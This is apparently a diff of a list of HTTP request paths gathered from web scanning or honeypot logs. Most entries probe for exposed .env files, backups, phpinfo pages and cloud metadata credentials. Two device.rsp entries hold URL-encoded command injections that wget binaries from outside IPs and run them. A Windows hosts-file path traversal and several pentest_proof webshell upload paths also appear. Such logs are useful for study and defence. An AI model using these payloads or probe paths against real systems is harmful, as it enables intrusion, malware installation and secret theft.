 config/deepseek.json?v=18e621108645edf3
 config/default.json?v=18e6211c3e3f2790
 config/elevenlabs.json?v=18e62110973d9455
-config/env/mailjet_keys.env
 config/environments/development.rb
 config/environments/production.rb
 config/environments/staging.rb
@@ -5880,7 +5931,6 @@ config/staging.js
 config/staging.php
 config/staging.yml
 config/storage.yml?v=18e6211166b9bad0
-config/test.env.js
 config/together.json?v=18e62110993dbfda
 config/vertex.json?v=18e62110e24f387e
 config/voyage.json?v=18e6211062865aa0
@@ -5909,7 +5959,6 @@ controller/api/post.js?v=18e6211c9ba78e56
 controllers/.env
 controllers/settings.js?v=18e6211c9461fd05
 controlpanel
-core/.env.save
 core/.env?v=18e62111b26a6232
 core/.env?v=jyDte
 core/auth/login/
@@ -5933,8 +5982,6 @@ crm/.env?v=Pd0uR
 cron/.env?v=18e621124fe7eb4d
 ctrlt/DeviceUpgrade_1
 cugc066buj57v6
-current/.env.bak
-current/.env.dev
 customer/account/create/
 customer/account/login/
 cve202615748/
@@ -5947,7 +5994,6 @@ dashboard/phpinfo.php?v=18e621123f1f8576
 data
 data.tar.gz
 data/backup.zip
-data/config.env
 data/env
 database.sql.gz?v=18e6211c798d180e
 database.sql.zip
@@ -5961,7 +6007,6 @@ dbconfig.js?v=18e6211c049a818e
 de2api/datasource/validate
 de3kru7bnabq2w
 debug.log?v=18e6211e0b836963
-debug/.env
 debug/default/view?panel=config/frontend_dev.php
 debug/default/view?v=18e62110c11472ea
 debug/pprof/
@@ -5977,14 +6022,9 @@ default.shtml
 demo.zip
 deploy.tar.gz
 deploy.zip
-deploy/.env.bak
-deploy/.env.dev
-deploy/.env.dist
-deploy/.env.local
 deploy/.env?v=18e6211f68e514aa
 deploy/k8s/deployment.yaml?v=18e6211fa0167be3
 deployment-rpc/enableStrongSwanTunnel
-deployment/.env.dist
 design/assets/css/main.css/.env
 design/assets/js/jquery.min.js/.env
 design/assets/js/main.js/.env
@@ -5993,19 +6033,14 @@ design/assets/js/util.js/.env
 desktop/.env
 dev.zip
 dev/.env?v=18e621125214986f
-developer/.env.local
-developer/config.env
 development.yml
 development.zip
-development/.env.bak
-development/.env.dev
 development/.env?v=18e62111ad3564f8
 developmentserver/metadatauploader?CONTENTTYPE=MODEL&CLIENT=1
 device.rsp?opt=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=wget+http%3A%2F%2F94.26.106.220%2Fbullshi
 device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.89%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20dvr
 disclaimer.php/.env
 dist.tar.gz
-django.env
 django.tar.gz
 dknp3y2yhmw5ux
 dl/dlzc/yd/ini
@@ -6063,18 +6098,14 @@ eshccklq8l0hpe
 etc/.env?v=18e6211f56d690ca
 events/.env
 example.com:443
-example/example.env
 export/backup.zip
 export/db.sql.gz
 exports/.env
 expression
 extensions/.env
-extensions/payment/paypal.env
 extlib/.env
 extlib/.env?v=oiZjn
 f4161vocswe7i0
-fRoNtEnD/.eNv
-feature/.env.bak
 feed/.env
 feedback/
 filament/login
@@ -6095,16 +6126,11 @@ form.html
 form/
 forms/
 fortisandbox/
-forums/.env
 frontend.zip
 frontend/.env.local?v=18e6211f308dbcb2
-frontend/.env.production
-frontend/.env.staging
 frontend/.env?v=18e6211f31fc249a
 frontend_dev.php/$
 fucpms8rb50ywr
-function/.env.local
-function/config.env
 functions/.env?v=18e6211f7dd860d6
 functions/v1/
 gateway/.env
@@ -6145,7 +6171,6 @@ helm/values.yaml?v=18e6211c66ba8592
 helper.js
 helper.js?v=18e62110d8cb5194
 helper/EmailHelper.js?v=18e6211cb12e7c74
-helper/config.env
 helpers/.env
 helpers/utility.js?v=18e6211cb3ae923a
 hnd69lwouaqmnv
@@ -6303,16 +6328,11 @@ lambda/.env?v=18e6211f7dcdfb73
 lara/info.php?v=18e6211ccc7d897d
 lara/phpinfo.php?v=18e6211ccc93abfd
 laradock/docker-compose.yml
-laravel-artisa/.env
 laravel.tar.gz
 laravel.zip
-laravel/.env.prod
 laravel/.env?v=18e6211277a709e7
 laravel/core/.env?v=18e6211276638bbd
 laravel/info.php?v=18e6211cc2f10c01
-laravel/storage/.env
-laravel1/.env
-laravel2/.env
 latest/meta-data/
 latest/meta-data/iam/security-credentials/
 legacy/.env?v=KVPEb
@@ -6368,7 +6388,6 @@ magento.zip
 mail.php
 mail/.env?v=18e621127679c721
 mailchimp.env
-mailer.env
 mailer/.env?v=18e621126d523e83
 mailgun.json
 mailinspector/login.php
@@ -6470,7 +6489,6 @@ nmaplowercheck1796685088
 nmaplowercheck1796685091
 nobmjdpnfmvoid
 node.zip
-node/.env.production
 node/.env_example?v=18e6211cd7678580
 node/1.json
 node_modules/.env?v=18e62112617703ad
@@ -6589,7 +6607,6 @@ phpmyadmin/
 phpmyadmin?v=18e6211cfb5288ed
 pipeline.zip
 platform/%2eenv?v=xgirq
-platform/.env/conf/.env
 playground
 plugins/%252eenv
 plugins/%2eenv?v=g4Qpf
@@ -6634,7 +6651,6 @@ profiles/.env?v=QzUbp
 project/%2eenv?v=zNImN
 project/settings/production.py
 projects.zip
-projects/.env
 proxy/%2eenv?v=hSu38
 pub/static/
 public/.env?v=18e621126abdd4d0
@@ -6643,7 +6659,6 @@ public/.git/HEAD
 public/.git/reconx-e1a047cffa17
 public/js/config.js
 public/js/main.js?v=18e6211124fc5227
-public/laravel/.env
 public/wp-config.php
 public_html.zip?v=18e6211c4f78a560
 pulse
@@ -6656,7 +6671,6 @@ query?q=SHOW+DIAGNOSTICS
 queues/.env
 quote/
 r09pfxa2iztjq3
-rEgIsTeR/.eNv
 rails.zip
 rails/info/routes
 railway.json?v=18e6211e43f3c946
@@ -6672,7 +6686,6 @@ redis/.env
 redis/info
 redis/keys
 register/
-registration/.env
 remix/.env
 remote/login.php
 remote/login?lang=GB2312
@@ -6708,7 +6721,6 @@ s3/bucket
 s3/bucket.env?v=scLwO
 s3/buckets
 s4z1do2aazin0k
-sEnDgRiD/.eNv
 salesforce/.env
 sanctum/csrf-cookie
 sapi/debug/default/view
@@ -6822,7 +6834,6 @@ site_2026.zip
 sites/%252eenv
 sites/%2eenv?v=PtoZJ
 sites/default/%2eenv?v=FfIl1
-sites/default/.env
 sites/default/config.php
 sites/default/settings.local.php
 sito/wp-includes/wlwmanifest.xml
@@ -6864,7 +6875,6 @@ sslvpn/login
 sslvpn/portal.html
 sslvpnclient?launchplatform=mac&neProto=3&supportipv6=yes
 sso/login.php
-st/.env
 stability/.env?v=18e62112545d867f
 stage/%252eenv
 stager64
@@ -6935,10 +6945,8 @@ swagger/v1/swagger.json?v=18e6211c908e7662
 swagger/v2/swagger.json
 symfony.tar.gz
 symfony.zip
-symfony/.env.local
 symfony/_profiler
 sys/info.php
-sysadmin/.env
 sysinfo.php
 system/config.php
 system/gwinfo
@@ -6969,7 +6977,6 @@ tile.vf?style=68&size=2&scale=0&v=20199166&z=15&x=17874&y=11362&vertical_datum=w
 tile.vf?style=68&size=2&scale=0&v=20282750&z=15&x=17874&y=11362&vertical_datum=wgs84&vlang=en&preflight=2&accessKey=1795354979_4519452288174377600_%2F_ZYKE4ZmcrS3%2BocMlDE1UGt1hE50%2BiSoM3h0EU3hTMds%3D
 tls/.env
 tmp/%2eenv?v=G5ceu
-tmp/.env.local
 tmp/.env?v=G5ceu
 tmp/backup.zip
 tmp/site.zip
@@ -6985,7 +6992,6 @@ translate_a/single?client=gtx&sl=en&tl=zh-CN&dt=t&q=test
 tree
 trufusionPortal/getCobrandingData?cobrandingImageName=../../../../../../Windows/System32/drivers/etc/hosts
 trufusionPortal/getProjectList?userId=1
-uSeRs/.EnV
 uh30sys4caicyz
 ui/
 ui/.env?v=LhWTL
@@ -7018,7 +7024,6 @@ utils/.env
 utils/.env?v=Or0pV
 utils/openai.js?v=18e62111264863fc
 utils/s3-aws.js
-v0/.env
 v1.40/containers/json
 v1/.env?v=hF4am
 v1/agent/self
@@ -7070,7 +7075,6 @@ web/config.js
 web/debug/default/view
 web/wp-includes/wlwmanifest.xml
 web_2024.zip
-webadmin/.env
 webapp/.env
 webclient/
 webpack.config.js?v=18e6211f8eca67f6
@@ -7147,14 +7151,11 @@ wp-content/plugins/blueimp-jquery-file-upload/server/php/files/pentest_proof_6c9
 wp-content/plugins/blueimp-jquery-file-upload/server/php/index.php
 wp-content/plugins/contact-form-7-db/img/pentest_proof_6c9f30.php
 wp-content/plugins/contact-form-7-db/img/upload.php
-wp-content/plugins/dzs-videogallery/class_parts/.env
 wp-content/plugins/export-wp-page-to-static-html/README.txt
 wp-content/plugins/formcraft/file-upload/server/content/files/pentest_proof_6c9f30.php
 wp-content/plugins/formcraft/file-upload/server/content/upload.php
 wp-content/plugins/forminator/forminator.php
 wp-content/plugins/forminator/readme.txt
-wp-content/plugins/jekyll-exporter/.env
-wp-content/plugins/mm-plugin/inc/vendors/.env
 wp-content/plugins/some-plugin/config.php
 wp-content/plugins/wp-file-manager/lib/files/pentest_proof_6c9f30.php
 wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php
